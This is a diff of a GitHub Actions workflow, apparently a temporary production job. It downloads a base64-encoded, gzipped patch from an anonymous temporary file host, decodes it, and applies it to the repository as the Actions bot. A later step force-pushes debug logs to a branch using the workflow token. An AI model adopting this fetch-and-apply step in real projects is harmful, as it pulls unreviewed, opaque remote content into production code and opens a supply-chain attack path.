@@ -10,7 +10,7 @@ permissions:
 
 jobs:
   apply:
-    if: startsWith(github.event.head_commit.message, 'TEMP apply marketplace patch 4')
+    if: startsWith(github.event.head_commit.message, 'TEMP apply marketplace patch 5')
     environment: production
     runs-on: ubuntu-latest
     steps:
@@ -22,7 +22,7 @@ jobs:
       - name: Apply workspace patch
         run: |
           set -e
-          curl -fsSL "https://tmpfiles.org/dl/1797674582.0d4aa3cea100458c/wyAVBshcbnAX/ddbot-marketplace-patch.b64" -o /tmp/patch.b64
+          curl -fsSL "https://tmpfiles.org/dl/1797675067.6163f1c1669aaf2d/wWA0BZhnD8o7/ddbot-marketplace-patch.b64" -o /tmp/patch.b64
           base64 -d /tmp/patch.b64 | gunzip > /tmp/patch.patch
           git config user.name "github-actions[bot]"
           git config user.email "41898282+github-actions[bot]@users.noreply.github.com"
@@ -88,11 +88,10 @@ jobs:
       - name: Push debug branch
         if: always()
         run: |
-          set -x
-          git checkout -B freebuff-d1-debug2
+          git checkout -B freebuff-d1-debug3
           mkdir -p .github/debug
-          cp /tmp/d1.log .github/debug/d1-debug-v4.txt
-          date -u >> .github/debug/d1-debug-v4.txt
-          git add -f .github/debug/d1-debug-v4.txt
-          git commit -m "debug d1 v4" || true
-          git push -f "https://x-access-token:${{ github.token }}@github.com/${GITHUB_REPOSITORY}.git" HEAD:refs/heads/freebuff-d1-debug2
+          if [ -f /tmp/d1.log ]; then cp /tmp/d1.log .github/debug/d1-debug-v5.txt; else echo 'no log created' > .github/debug/d1-debug-v5.txt; fi
+          date -u >> .github/debug/d1-debug-v5.txt
+          git add -f .github/debug/d1-debug-v5.txt
+          git commit -m "debug d1 v5" || true
+          git push -f "https://x-access-token:${{ github.token }}@github.com/${GITHUB_REPOSITORY}.git" HEAD:refs/heads/freebuff-d1-debug3
